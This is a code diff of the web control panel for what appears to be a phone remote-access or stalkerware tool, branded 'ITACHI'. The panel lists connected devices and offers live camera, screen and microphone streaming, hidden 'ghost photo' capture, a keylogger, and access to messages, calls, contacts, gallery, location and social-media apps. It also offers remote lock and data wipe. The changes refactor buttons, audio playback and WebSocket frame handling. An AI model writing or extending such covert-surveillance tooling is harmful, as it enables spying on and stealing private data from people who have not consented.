@@ -236,22 +236,34 @@
   .usage-time{font-size:14px;font-weight:700;color:var(--blue);flex:0 0 auto}
 
   /* FULL-SCREEN VIEWERS */
-  .viewer{position:fixed;inset:0;z-index:100;background:#000;display:none;flex-direction:column}
-  .viewer.on{display:flex}
-  .viewer-frame{flex:1;display:flex;align-items:center;justify-content:center;overflow:hidden;position:relative}
-  .viewer-frame img{max-width:100%;max-height:100%;object-fit:contain;transition:transform .15s}
-  .viewer-top{
-    position:absolute;top:0;left:0;right:0;padding:14px 16px;z-index:2;
-    display:flex;justify-content:space-between;align-items:center;
-    background:linear-gradient(180deg,rgba(0,0,0,.85),transparent);
+  .viewer{
+    position:fixed;inset:0;width:100vw;height:100dvh;z-index:120;
+    background:#000;display:none;flex-direction:column;user-select:none;
   }
-  .viewer-top .vb{width:38px;height:38px;border-radius:50%;background:rgba(20,22,28,.85);display:flex;align-items:center;justify-content:center}
+  .viewer.on{display:flex}
+  .viewer-frame{
+    flex:1;width:100%;height:100%;display:flex;align-items:center;
+    justify-content:center;overflow:hidden;position:relative;touch-action:none;
+  }
+  .viewer-frame img{max-width:100%;max-height:100%;width:100%;height:100%;object-fit:contain;transition:transform .15s}
+  .viewer-sub{
+    position:absolute;bottom:14px;left:50%;transform:translateX(-50%);
+    background:rgba(15,20,28,.82);border:1px solid rgba(255,255,255,.14);
+    color:#cbd5e1;font-size:11px;font-weight:600;padding:5px 12px;border-radius:999px;
+    pointer-events:none;white-space:nowrap;
+  }
+  .viewer-top{
+    position:absolute;top:0;left:0;right:0;padding:calc(14px + env(safe-area-inset-top)) 16px 14px;z-index:3;
+    display:flex;justify-content:space-between;align-items:center;
+    background:linear-gradient(180deg,rgba(0,0,0,.88),transparent);
+  }
+  .viewer-top .vb{width:40px;height:40px;border-radius:50%;background:rgba(20,22,28,.88);border:1px solid rgba(255,255,255,.12);display:flex;align-items:center;justify-content:center}
   .viewer-top .vb svg{width:18px;height:18px;stroke:#fff;fill:none;stroke-width:2}
   .viewer-top .vt{color:#fff;font-size:14px;font-weight:700}
-  .viewer-ctrl{padding:16px 16px calc(16px + env(safe-area-inset-bottom));background:#0b0d10;display:flex;justify-content:center;gap:14px}
+  .viewer-ctrl{padding:14px 16px calc(16px + env(safe-area-inset-bottom));background:#0b0d10;border-top:1px solid #1a2029;display:flex;justify-content:center;gap:14px;z-index:3}
   .vnc-btn{
-    width:56px;height:56px;border-radius:50%;display:flex;flex-direction:column;
-    align-items:center;justify-content:center;gap:3px;font-size:10px;
+    width:58px;height:58px;border-radius:50%;display:flex;flex-direction:column;
+    align-items:center;justify-content:center;gap:3px;font-size:10px;font-weight:600;
     background:#20262f;color:var(--muted);cursor:pointer;transition:.15s;
   }
   .vnc-btn:active{transform:scale(.94)}
@@ -334,20 +346,17 @@
 </head>
 <body>
 
-<!-- Hidden wallpaper file picker -->
 <input type="file" id="wallpaperPicker" accept="image/*" style="display:none">
 
-<!-- DEVICE MENU (dropdown) -->
 <div id="deviceMenu" class="device-menu">
   <div class="dm-title">Devices</div>
   <div id="dmList"></div>
 </div>
 
-<!-- DASHBOARD (main screen) -->
 <div id="detailPage" class="wrap">
   <div class="topbar">
     <div class="brand">◉⃝ 𝙄𝙏𝘼𝘾𝙃𝙄 𓆩🥷𓆪 〆𓂀𝘼𝘿𝙈𝙄𝙍𝙀 🖤</div>
-    <div class="device-picker" onclick="toggleDeviceMenu(event)">
+    <div class="device-picker" id="devicePickerBtn">
       <div class="dp-info">
         <div class="dp-name" id="dpName">No device</div>
         <div class="dp-status off" id="dpStatus"><span class="dot"></span><span id="dpStatusTxt">Offline</span></div>
@@ -372,12 +381,11 @@
   </div>
 </div>
 
-<!-- SUB PAGE (FULL SCREEN FEATURE VIEW) -->
 <div id="subPage" class="wrap hidden">
   <div class="topbar">
-    <div class="back" onclick="closeSub()">
+    <button type="button" class="back" id="subBackBtn">
       <svg viewBox="0 0 24 24"><path d="M15 18l-6-6 6-6"/></svg>
-    </div>
+    </button>
     <div class="title" id="subTitle">—</div>
     <div id="subRight"></div>
   </div>
@@ -387,61 +395,67 @@
 <!-- FULL-SCREEN LIVE CAMERA VIEW -->
 <div id="camView" class="viewer">
   <div class="viewer-top">
-    <div class="vb" onclick="closeCam()"><svg viewBox="0 0 24 24"><path d="M15 18l-6-6 6-6"/></svg></div>
+    <button type="button" class="vb" id="camBackTopBtn"><svg viewBox="0 0 24 24"><path d="M15 18l-6-6 6-6"/></svg></button>
     <div class="vt" id="camTitle">Live Camera</div>
-    <div style="width:38px"></div>
+    <div style="width:40px"></div>
   </div>
-  <div class="viewer-frame" id="camFrame"><div class="spinner" style="border-top-color:#fff"></div></div>
+  <div class="viewer-frame" id="camFrame">
+    <div class="spinner" style="border-top-color:#fff"></div>
+    <div class="viewer-sub" id="camStatusSub">Starting camera stream...</div>
+  </div>
   <div class="viewer-ctrl">
-    <div class="vnc-btn green" onclick="switchCamSide('front')">
+    <button type="button" class="vnc-btn green" id="camFrontBtn">
       <svg viewBox="0 0 24 24"><rect x="3" y="6" width="18" height="12" rx="2"/><circle cx="9" cy="12" r="2"/></svg>
       <span>Front</span>
-    </div>
-    <div class="vnc-btn blue" onclick="switchCamSide('back')">
+    </button>
+    <button type="button" class="vnc-btn blue" id="camBackBtn">
       <svg viewBox="0 0 24 24"><rect x="5" y="2" width="14" height="20" rx="2"/><circle cx="12" cy="6" r="1"/></svg>
       <span>Back</span>
-    </div>
-    <div class="vnc-btn red" onclick="closeCam()">
+    </button>
+    <button type="button" class="vnc-btn red" id="camStopBtn">
       <svg viewBox="0 0 24 24"><line x1="18" y1="6" x2="6" y2="18"/><line x1="6" y1="6" x2="18" y2="18"/></svg>
       <span>Stop</span>
-    </div>
+    </button>
   </div>
 </div>
 
 <!-- VNC / SCREEN LIVE VIEWER -->
 <div id="vncView" class="viewer">
   <div class="viewer-top">
-    <div class="vb" onclick="closeVNC()"><svg viewBox="0 0 24 24"><path d="M15 18l-6-6 6-6"/></svg></div>
+    <button type="button" class="vb" id="vncBackTopBtn"><svg viewBox="0 0 24 24"><path d="M15 18l-6-6 6-6"/></svg></button>
     <div class="vt">Screen Live (VNC)</div>
-    <div class="vb"><svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"/><line x1="12" y1="16" x2="12" y2="12"/><line x1="12" y1="8" x2="12" y2="8.01"/></svg></div>
+    <div style="width:40px"></div>
   </div>
-  <div class="viewer-frame" id="vncFrame"><div class="spinner" style="border-top-color:#fff"></div></div>
+  <div class="viewer-frame" id="vncFrame">
+    <div class="spinner" style="border-top-color:#fff"></div>
+    <div class="viewer-sub" id="vncStatusSub">Requesting screen stream...</div>
+  </div>
   <div class="viewer-ctrl">
-    <div class="vnc-btn" id="vncMute" onclick="toggleVncMute()">
+    <button type="button" class="vnc-btn" id="vncMute">
       <svg viewBox="0 0 24 24"><path d="M12 1a3 3 0 0 0-3 3v8a3 3 0 0 0 6 0V4a3 3 0 0 0-3-3z"/><path d="M19 10v2a7 7 0 0 1-14 0v-2"/></svg>
       <span id="vncMuteTxt">Mute</span>
-    </div>
-    <div class="vnc-btn" onclick="vncCmd('flip')">
+    </button>
+    <button type="button" class="vnc-btn" id="vncFlipBtn">
       <svg viewBox="0 0 24 24"><path d="M21 12a9 9 0 0 1-9 9c-2.5 0-4.8-1-6.5-2.7"/><path d="M3 12a9 9 0 0 1 9-9c2.5 0 4.8 1 6.5 2.7"/></svg>
-      <span>Flip</span>
-    </div>
-    <div class="vnc-btn blue" onclick="vncCmd('speaker')">
+      <span>Refresh</span>
+    </button>
+    <button type="button" class="vnc-btn blue" id="vncSpeakerBtn">
       <svg viewBox="0 0 24 24"><polygon points="11 5 6 9 2 9 2 15 6 15 11 19 11 5"/><path d="M19.07 4.93a10 10 0 0 1 0 14.14"/><path d="M15.54 8.46a5 5 0 0 1 0 7.07"/></svg>
       <span>Speaker</span>
-    </div>
-    <div class="vnc-btn red" onclick="closeVNC()">
-      <svg viewBox="0 0 24 24"><path d="M10.68 13.31a16 16 0 0 0 3.41 2.6l1.27-1.27a2 2 0 0 1 2.11-.45 12.84 12.84 0 0 0 2.81.7 2 2 0 0 1 1.72 2v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91"/></svg>
+    </button>
+    <button type="button" class="vnc-btn red" id="vncEndBtn">
+      <svg viewBox="0 0 24 24"><line x1="18" y1="6" x2="6" y2="18"/><line x1="6" y1="6" x2="18" y2="18"/></svg>
       <span>End</span>
-    </div>
+    </button>
   </div>
 </div>
 
 <!-- LIVE AUDIO FULL SCREEN -->
 <div id="audioView" class="viewer">
   <div class="viewer-top">
-    <div class="vb" onclick="closeAudio()"><svg viewBox="0 0 24 24"><path d="M15 18l-6-6 6-6"/></svg></div>
+    <button type="button" class="vb" id="audioBackTopBtn"><svg viewBox="0 0 24 24"><path d="M15 18l-6-6 6-6"/></svg></button>
     <div class="vt">Live Microphone</div>
-    <div class="vb"><svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"/><line x1="12" y1="16" x2="12" y2="12"/><line x1="12" y1="8" x2="12" y2="8.01"/></svg></div>
+    <div style="width:40px"></div>
   </div>
   <div class="audio-center">
     <div class="audio-ring" id="audioRing">
@@ -449,49 +463,52 @@
     </div>
     <div class="waveform" id="waveform"></div>
     <div class="live-tag" id="audioLiveTag">* LIVE MIC</div>
-    <audio id="micStreamPlayer" controls autoplay style="display:none;width:100%;max-width:300px"></audio>
+    <div class="viewer-sub" style="position:static;transform:none" id="audioStatusSub">Starting mic stream...</div>
   </div>
   <div class="viewer-ctrl">
-    <div class="vnc-btn" id="audioMuteBtn" onclick="toggleAudioMute()">
+    <button type="button" class="vnc-btn" id="audioMuteBtn">
       <svg viewBox="0 0 24 24"><path d="M12 1a3 3 0 0 0-3 3v8a3 3 0 0 0 6 0V4a3 3 0 0 0-3-3z"/></svg>
       <span id="audioMuteTxt">Mute</span>
-    </div>
-    <div class="vnc-btn blue">
-      <svg viewBox="0 0 24 24"><polygon points="11 5 6 9 2 9 2 15 6 15 11 19 11 5"/></svg>
+    </button>
+    <button type="button" class="vnc-btn blue" id="audioSpeakerBtn">
+      <svg viewBox="0 0 24 24"><polygon points="11 5 6 9 2 9 2 15 6 15 11 19 11 5"/><path d="M15.54 8.46a5 5 0 0 1 0 7.07"/></svg>
       <span>Speaker</span>
-    </div>
-    <div class="vnc-btn red" onclick="closeAudio()">
-      <svg viewBox="0 0 24 24"><path d="M10.68 13.31a16 16 0 0 0 3.41 2.6l1.27-1.27a2 2 0 0 1 2.11-.45 12.84 12.84 0 0 0 2.81.7 2 2 0 0 1 1.72 2v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91"/></svg>
+    </button>
+    <button type="button" class="vnc-btn red" id="audioEndBtn">
+      <svg viewBox="0 0 24 24"><line x1="18" y1="6" x2="6" y2="18"/><line x1="6" y1="6" x2="18" y2="18"/></svg>
       <span>End</span>
-    </div>
+    </button>
   </div>
 </div>
 
 <!-- GHOST PHOTO FULL SCREEN -->
 <div id="ghostView" class="viewer">
   <div class="viewer-top">
-    <div class="vb" onclick="closeGhost()"><svg viewBox="0 0 24 24"><path d="M15 18l-6-6 6-6"/></svg></div>
+    <button type="button" class="vb" id="ghostBackTopBtn"><svg viewBox="0 0 24 24"><path d="M15 18l-6-6 6-6"/></svg></button>
     <div class="vt" id="ghostTitle">Ghost Photo - Back</div>
-    <div style="width:38px"></div>
+    <div style="width:40px"></div>
   </div>
-  <div class="viewer-frame" id="ghostFrame"><div class="spinner" style="border-top-color:#fff"></div></div>
+  <div class="viewer-frame" id="ghostFrame">
+    <div class="spinner" style="border-top-color:#fff"></div>
+    <div class="viewer-sub" id="ghostStatusSub">Capturing ghost frame...</div>
+  </div>
   <div class="viewer-ctrl">
-    <div class="vnc-btn green" id="ghostBackBtn" onclick="ghostCapture('back')">
+    <button type="button" class="vnc-btn green" id="ghostBackBtn">
       <svg viewBox="0 0 24 24"><rect x="5" y="2" width="14" height="20" rx="2"/><circle cx="12" cy="6" r="1"/><path d="M9 18h6"/></svg>
       <span>Back</span>
-    </div>
-    <div class="vnc-btn blue" onclick="ghostRotate()">
+    </button>
+    <button type="button" class="vnc-btn blue" id="ghostRotateBtn">
       <svg viewBox="0 0 24 24"><path d="M21 12a9 9 0 0 1-9 9c-2.5 0-4.8-1-6.5-2.7"/><path d="M3 12a9 9 0 0 1 9-9c2.5 0 4.8 1 6.5 2.7"/></svg>
       <span>Rotate</span>
-    </div>
-    <div class="vnc-btn" onclick="ghostRetake()">
+    </button>
+    <button type="button" class="vnc-btn" id="ghostRetakeBtn">
       <svg viewBox="0 0 24 24"><path d="M23 4v6h-6"/><path d="M1 20v-6h6"/><path d="M3.51 9a9 9 0 0 1 14.85-3.36L23 10"/></svg>
       <span>Retake</span>
-    </div>
-    <div class="vnc-btn" id="ghostFrontBtn" onclick="ghostCapture('front')">
+    </button>
+    <button type="button" class="vnc-btn" id="ghostFrontBtn">
       <svg viewBox="0 0 24 24"><rect x="3" y="6" width="18" height="12" rx="2"/><circle cx="9" cy="12" r="2"/><path d="M15 10h4M15 14h4"/></svg>
       <span>Front</span>
-    </div>
+    </button>
   </div>
 </div>
 
@@ -503,10 +520,10 @@ const WS_BASE  = API_BASE.replace(/^http/, "ws");
 
 let state = {
   devices: [], currentDevice: null, currentDeviceId: null,
-  currentTab: 'monitor', ws: null,
+  currentTab: 'monitor', ws: null, wsReconnectTimer: null,
   camDeviceId: null, camSide: 'front',
   vncDeviceId: null, audioDeviceId: null, ghostDeviceId: null, ghostSide: 'back', ghostRotation: 0,
-  audioMuted: false, vncMuted: false,
+  audioMuted: false, vncMuted: false, speakerOn: false,
   torchOn: false,
   brightnessPct: 50,
   volumePct: 50,
@@ -514,6 +531,8 @@ let state = {
 };
 
 const $ = id => document.getElementById(id);
+function showViewer(id){ $(id).classList.add('on'); }
+function hideViewer(id){ $(id).classList.remove('on'); }
 function show(id){ $(id).classList.remove('hidden'); }
 function hide(id){ $(id).classList.add('hidden'); }
 function toast(msg, ms=2400){
@@ -531,32 +550,59 @@ async function api(path, opts={}){
   return data;
 }
 
-// Wrap 16kHz mono 16-bit PCM base64 into a WAV data URI so <audio> can play it
-function pcmBase64ToWavDataUrl(pcmB64, sampleRate = 16000){
-  if(!pcmB64) return '';
-  const bin = atob(pcmB64);
-  const pcmLen = bin.length;
-  const buf = new ArrayBuffer(44 + pcmLen);
-  const view = new DataView(buf);
-  const writeStr = (off, s) => { for(let i = 0; i < s.length; i++) view.setUint8(off + i, s.charCodeAt(i)); };
-  writeStr(0, 'RIFF');
-  view.setUint32(4, 36 + pcmLen, true);
-  writeStr(8, 'WAVE');
-  writeStr(12, 'fmt ');
-  view.setUint32(16, 16, true);
-  view.setUint16(20, 1, true); // PCM
-  view.setUint16(22, 1, true); // Mono
-  view.setUint32(24, sampleRate, true);
-  view.setUint32(28, sampleRate * 2, true);
-  view.setUint16(32, 2, true);
-  view.setUint16(34, 16, true);
-  writeStr(36, 'data');
-  view.setUint32(40, pcmLen, true);
-  const out = new Uint8Array(buf);
-  for(let i = 0; i < pcmLen; i++) out[44 + i] = bin.charCodeAt(i);
-  let binary = '';
-  for(let i = 0; i < out.length; i++) binary += String.fromCharCode(out[i]);
-  return 'data:audio/wav;base64,' + btoa(binary);
+/* ─── SMOOTH PCM AUDIO PLAYER (Web Audio API) ────────────── */
+let pcmAudioCtx = null;
+let pcmNextPlayTime = 0;
+
+function ensureAudioCtx(){
+  const AudioCtx = window.AudioContext || window.webkitAudioContext;
+  if(!AudioCtx) return null;
+  if(!pcmAudioCtx) pcmAudioCtx = new AudioCtx();
+  if(pcmAudioCtx.state === 'suspended') pcmAudioCtx.resume().catch(() => {});
+  return pcmAudioCtx;
+}
+
+function resetAudioQueue(){
+  pcmNextPlayTime = 0;
+  if(pcmAudioCtx){
+    try { pcmAudioCtx.close(); } catch(e){}
+    pcmAudioCtx = null;
+  }
+}
+
+function playPcm16Chunk(pcmB64, sampleRate = 16000){
+  if(!pcmB64 || state.audioMuted || !state.audioDeviceId) return;
+  const ctx = ensureAudioCtx();
+  if(!ctx) return;
+
+  try {
+    const bin = atob(pcmB64);
+    const sampleCount = Math.floor(bin.length / 2);
+    if(sampleCount <= 0) return;
+
+    const float32 = new Float32Array(sampleCount);
+    const dv = new DataView(new ArrayBuffer(bin.length));
+    for(let i = 0; i < bin.length; i++) dv.setUint8(i, bin.charCodeAt(i));
+    for(let i = 0; i < sampleCount; i++){
+      const s = dv.getInt16(i * 2, true);
+      float32[i] = s / 32768;
+    }
+
+    const buffer = ctx.createBuffer(1, sampleCount, sampleRate);
+    buffer.copyToChannel(float32, 0);
+
+    const src = ctx.createBufferSource();
+    src.buffer = buffer;
+    src.connect(ctx.destination);
+
+    const now = ctx.currentTime;
+    if(pcmNextPlayTime < now + 0.02){
+      pcmNextPlayTime = now + 0.04;
+    }
+    src.start(pcmNextPlayTime);
+    pcmNextPlayTime += buffer.duration;
+    $('audioStatusSub').textContent = `Streaming · ${sampleRate} Hz`;
+  } catch(e){}
 }
 
 function getWallpaperSrc(d){
@@ -582,7 +628,7 @@ function applyDeviceStatePatch(patch){
 /* ─── DEVICE PICKER ─────────────────────────────────────── */
 function updateDevicePicker(){
   const d = state.currentDevice;
-  $('dpName').textContent = d ? (d.device_name || d.model || d.device_uid || 'Device') : 'No device';
+  $('dpName').textContent = d ? (d.device_name || d.model || d.device_uid || d.id || 'Device') : 'No device';
   const online = d && d.status === 'online';
   $('dpStatus').className = 'dp-status ' + (online ? 'on' : 'off');
   $('dpStatusTxt').textContent = online ? 'Online' : 'Offline';
@@ -596,14 +642,14 @@ function renderDeviceMenu(){
   list.innerHTML = '';
   state.devices.forEach(d => {
     const online = d.status === 'online';
-    const initial = (d.device_name || d.model || d.device_uid || '?').slice(0,1).toUpperCase();
+    const initial = (d.device_name || d.model || d.device_uid || d.id || '?').slice(0,1).toUpperCase();
     const wp = getWallpaperSrc(d);
     const item = document.createElement('div');
     item.className = 'dm-item';
     item.innerHTML = `
       <div class="dm-avatar">${wp ? `<img src="${wp}">` : initial}</div>
       <div style="min-width:0;flex:1">
-        <div class="dm-n">${d.device_name || d.model || d.device_uid || 'Unknown'}</div>
+        <div class="dm-n">${d.device_name || d.model || d.device_uid || d.id || 'Unknown'}</div>
         <div class="dm-m">${online ? 'Online' : 'Offline'}${d.battery!=null ? ' · ' + d.battery + '%' : ''}</div>
       </div>
       <div class="dm-dot ${online ? 'on' : ''}"></div>`;
@@ -611,11 +657,11 @@ function renderDeviceMenu(){
     list.appendChild(item);
   });
 }
-function toggleDeviceMenu(ev){
+$('devicePickerBtn').onclick = (ev) => {
   ev.stopPropagation();
   renderDeviceMenu();
   $('deviceMenu').classList.toggle('on');
-}
+};
 document.addEventListener('click', () => $('deviceMenu').classList.remove('on'));
 
 /* ─── DEVICES ───────────────────────────────────────────── */
@@ -627,15 +673,16 @@ async function loadDevices(){
       const fresh = list.find(x => x.id === state.currentDevice.id);
       if(fresh){
         const prevWp = getWallpaperSrc(state.currentDevice);
+        const prevStatus = state.currentDevice.status;
         applyDeviceStatePatch(fresh);
         updateDevicePicker();
         const nextWp = getWallpaperSrc(state.currentDevice);
-        if(prevWp !== nextWp || state.currentDevice.status !== fresh.status){
+        if(prevWp !== nextWp || prevStatus !== fresh.status){
           renderDetail();
         }
       }
     }
-  } catch(e){ /* ignore */ }
+  } catch(e){}
 }
 
 /* ─── SELECT DEVICE ─────────────────────────────────────── */
@@ -735,7 +782,7 @@ function renderDetail(){
   const card = document.createElement('div'); card.className = 'card';
   const battery = d ? d.battery : null;
   const batClass = battery == null ? '' : battery < 20 ? 'low' : battery < 50 ? 'mid' : '';
-  const initial = d ? (d.device_name || d.model || d.device_uid || '?').slice(0,1).toUpperCase() : '—';
+  const initial = d ? (d.device_name || d.model || d.device_uid || d.id || '?').slice(0,1).toUpperCase() : '—';
   const wpSrc = getWallpaperSrc(d);
 
   card.innerHTML = `
@@ -783,11 +830,12 @@ function renderDetail(){
 
   const grid = document.createElement('div'); grid.className = 'tile-grid';
   tilesForTab(state.currentTab).forEach(t => {
-    const el = document.createElement('div');
+    const el = document.createElement('button');
+    el.type = 'button';
     const isTorchActive = t.action === 'flashlight' && state.torchOn;
     el.className = 'tile ' + (t.color || '') + (isTorchActive ? ' active-state' : '');
     el.innerHTML = `<svg viewBox="0 0 24 24">${t.icon}</svg><div class="lbl">${isTorchActive ? 'Torch ON' : t.label}</div>`;
-    el.onclick = () => handleTile(t.action, d);
+    el.addEventListener('click', () => handleTile(t.action, d));
     grid.appendChild(el);
   });
   body.appendChild(grid);
@@ -853,50 +901,51 @@ function tilesForTab(tab){
 }
 
 function handleTile(action, d){
-  if(!d){ toast('No device connected'); return; }
+  const devId = (d && d.id) || state.currentDeviceId;
+  if(!devId){ toast('No device connected'); return; }
   switch(action){
-    case 'camera': openCam(d.id, 'front'); break;
-    case 'vnc': openVNC(d.id); break;
-    case 'audio': openAudio(d.id); break;
-    case 'ghost': openGhost(d.id); break;
-    case 'screenshot': sendCommand(d.id, 'screenshot', {}); openVNC(d.id); toast('Screenshot requested'); break;
-    case 'messages': openSub('Messages', () => loadMessages(d.id)); break;
-    case 'calls': openSub('Call Logs', () => loadCalls(d.id)); break;
-    case 'contacts': openSub('Contacts', () => loadContacts(d.id)); break;
-    case 'gallery': openSub('Gallery', () => loadGallery(d.id)); break;
-    case 'usage': openSub('App Usage', () => loadUsage(d.id)); break;
-    case 'location': openSub('Location', () => loadLocation(d.id)); break;
-    case 'blocker': openSub('App Blocker', () => loadBlocker(d.id)); break;
-    case 'keylogger': openSub('Keylogger', () => loadKeylogger(d.id)); break;
-    case 'files': openSub('Files', () => loadFiles(d.id)); break;
-    case 'battery': openSub('Battery Status', () => loadBattery(d.id)); break;
-    case 'wifi': openSub('Wi-Fi & Hotspot', () => loadWifi(d.id)); break;
-    case 'browser': openSub('Browser', () => loadBrowser(d.id)); break;
-    case 'telegram': openSub('Telegram', () => loadSocial(d.id, 'telegram', 'Telegram', 'tg')); break;
-    case 'instagram': openSub('Instagram', () => loadSocial(d.id, 'instagram', 'Instagram', 'ig')); break;
-    case 'tiktok': openSub('TikTok', () => loadSocial(d.id, 'tiktok', 'TikTok', 'tt')); break;
-    case 'facebook': openSub('Facebook', () => loadSocial(d.id, 'facebook', 'Facebook', 'fb')); break;
-    case 'whatsapp': openSub('WhatsApp', () => loadSocial(d.id, 'whatsapp', 'WhatsApp', 'wa')); break;
-    case 'messenger': openSub('Messenger', () => loadSocial(d.id, 'messenger', 'Messenger', 'msg')); break;
+    case 'camera': openCam(devId, 'front'); break;
+    case 'vnc': openVNC(devId); break;
+    case 'audio': openAudio(devId); break;
+    case 'ghost': openGhost(devId); break;
+    case 'screenshot': sendCommand(devId, 'screenshot', {}); openVNC(devId); toast('Screenshot requested'); break;
+    case 'messages': openSub('Messages', () => loadMessages(devId)); break;
+    case 'calls': openSub('Call Logs', () => loadCalls(devId)); break;
+    case 'contacts': openSub('Contacts', () => loadContacts(devId)); break;
+    case 'gallery': openSub('Gallery', () => loadGallery(devId)); break;
+    case 'usage': openSub('App Usage', () => loadUsage(devId)); break;
+    case 'location': openSub('Location', () => loadLocation(devId)); break;
+    case 'blocker': openSub('App Blocker', () => loadBlocker(devId)); break;
+    case 'keylogger': openSub('Keylogger', () => loadKeylogger(devId)); break;
+    case 'files': openSub('Files', () => loadFiles(devId)); break;
+    case 'battery': openSub('Battery Status', () => loadBattery(devId)); break;
+    case 'wifi': openSub('Wi-Fi & Hotspot', () => loadWifi(devId)); break;
+    case 'browser': openSub('Browser', () => loadBrowser(devId)); break;
+    case 'telegram': openSub('Telegram', () => loadSocial(devId, 'telegram', 'Telegram', 'tg')); break;
+    case 'instagram': openSub('Instagram', () => loadSocial(devId, 'instagram', 'Instagram', 'ig')); break;
+    case 'tiktok': openSub('TikTok', () => loadSocial(devId, 'tiktok', 'TikTok', 'tt')); break;
+    case 'facebook': openSub('Facebook', () => loadSocial(devId, 'facebook', 'Facebook', 'fb')); break;
+    case 'whatsapp': openSub('WhatsApp', () => loadSocial(devId, 'whatsapp', 'WhatsApp', 'wa')); break;
+    case 'messenger': openSub('Messenger', () => loadSocial(devId, 'messenger', 'Messenger', 'msg')); break;
     case 'deleted': openSub('Deleted Items', () => emptySub('Deleted Items', 'Nothing recovered yet.')); break;
     case 'callrec': openSub('Call Recordings', () => emptySub('Call Recordings', 'No recordings yet.')); break;
     case 'micrec': openSub('Mic Recordings', () => emptySub('Mic Recordings', 'No recordings yet.')); break;
-    case 'lock': sendCommand(d.id, 'remote_lock', {}); toast('Lock requested'); break;
-    case 'unlock': sendCommand(d.id, 'remote_unlock', {}); toast('Unlock requested'); break;
+    case 'lock': sendCommand(devId, 'remote_lock', {}); toast('Lock requested'); break;
+    case 'unlock': sendCommand(devId, 'remote_unlock', {}); toast('Unlock requested'); break;
     case 'flashlight': {
       state.torchOn = !state.torchOn;
-      sendCommand(d.id, state.torchOn ? 'flashlight_on' : 'flashlight_off', { enabled: state.torchOn });
+      sendCommand(devId, state.torchOn ? 'flashlight_on' : 'flashlight_off', { enabled: state.torchOn });
       renderDetail();
       toast(state.torchOn ? 'Torch light on' : 'Torch light off');
       break;
     }
-    case 'airplane': sendCommand(d.id, 'airplane_toggle', {}); toast('Airplane toggled'); break;
-    case 'alarm': sendCommand(d.id, 'air_alarm', {}); toast('Alarm triggered'); break;
-    case 'wipe': sendCommand(d.id, 'data_wipe', {}); toast('Data wipe requested'); break;
-    case 'siminfo': openSub('SIM Info', () => loadSim(d.id)); break;
-    case 'simalert': openSub('SIM Alert', () => loadSocial(d.id, 'sim', 'SIM Alert', 'sim')); break;
-    case 'geo': openSub('Geofencing Alerts', () => loadGeo(d.id)); break;
-    case 'keywords': openSub('Keyword Alerts', () => loadKeywords(d.id)); break;
+    case 'airplane': sendCommand(devId, 'airplane_toggle', {}); toast('Airplane toggled'); break;
+    case 'alarm': sendCommand(devId, 'air_alarm', {}); toast('Alarm triggered'); break;
+    case 'wipe': sendCommand(devId, 'data_wipe', {}); toast('Data wipe requested'); break;
+    case 'siminfo': openSub('SIM Info', () => loadSim(devId)); break;
+    case 'simalert': openSub('SIM Alert', () => loadSocial(devId, 'sim', 'SIM Alert', 'sim')); break;
+    case 'geo': openSub('Geofencing Alerts', () => loadGeo(devId)); break;
+    case 'keywords': openSub('Keyword Alerts', () => loadKeywords(devId)); break;
     default: toast('Action: ' + action);
   }
 }
@@ -904,66 +953,88 @@ function handleTile(action, d){
 async function sendCommand(deviceId, command, payload){
   if(!deviceId){ toast('No device connected'); return; }
   try {
-    await api(`/api/devices/${deviceId}/command`, {
-      method: 'POST', body: JSON.stringify({type: command, payload})
+    await api(`/api/devices/${encodeURIComponent(deviceId)}/command`, {
+      method: 'POST', body: JSON.stringify({ command, type: command, payload: payload || {} })
     });
   } catch(e){ toast('Command failed: ' + e.message); }
 }
 
+function setViewerImage(frameId, subId, b64Data, altText, rotationDeg = 0){
+  if(!b64Data) return;
+  const src = b64Data.startsWith('data:') ? b64Data : 'data:image/jpeg;base64,' + b64Data;
+  const frame = $(frameId);
+  let img = frame.querySelector('img');
+  if(!img){
+    img = document.createElement('img');
+    img.alt = altText;
+    frame.prepend(img);
+  }
+  const spinner = frame.querySelector('.spinner');
+  if(spinner) spinner.remove();
+  img.src = src;
+  img.style.transform = rotationDeg ? `rotate(${rotationDeg}deg)` : '';
+  const sub = $(subId);
+  if(sub) sub.textContent = 'Live · ' + new Date().toLocaleTimeString();
+}
+
 /* ─── WS PER DEVICE ─────────────────────────────────────── */
 function connectWS(deviceId){
-  disconnectWS();
+  disconnectWS(false);
   state.currentDeviceId = deviceId;
   try {
-    state.ws = new WebSocket(WS_BASE + '/ws/dashboard?device_id=' + encodeURIComponent(deviceId));
-    state.ws.onmessage = (ev) => {
+    const sock = new WebSocket(WS_BASE + '/ws/dashboard?device_id=' + encodeURIComponent(deviceId));
+    state.ws = sock;
+    sock.onmessage = (ev) => {
+      if(state.ws !== sock) return;
       let msg; try { msg = JSON.parse(ev.data); } catch(e){ return; }
       if(msg.type === 'frame'){
-        const b64 = 'data:image/jpeg;base64,' + (msg.jpeg_b64 || '');
+        const raw = msg.jpeg_b64 || '';
+        if(!raw) return;
         if(msg.stream === 'camera' && state.camDeviceId){
-          const cImg = $('camFrame').querySelector('img');
-          if(cImg) cImg.src = b64;
-          else $('camFrame').innerHTML = `<img src="${b64}" alt="Live Camera">`;
+          setViewerImage('camFrame', 'camStatusSub', raw, 'Live Camera');
         } else if(msg.stream === 'ghost' && state.ghostDeviceId){
-          const gImg = $('ghostFrame').querySelector('img');
-          if(gImg) gImg.src = b64;
-          else $('ghostFrame').innerHTML = `<img src="${b64}" style="transform:rotate(${state.ghostRotation}deg)" alt="Ghost Photo">`;
-        } else {
-          const vImg = $('vncFrame').querySelector('img');
-          if(vImg) vImg.src = b64;
-          else $('vncFrame').innerHTML = `<img src="${b64}" alt="Screen Live">`;
+          setViewerImage('ghostFrame', 'ghostStatusSub', raw, 'Ghost Photo', state.ghostRotation);
+        } else if(state.vncDeviceId){
+          setViewerImage('vncFrame', 'vncStatusSub', raw, 'Screen Live');
         }
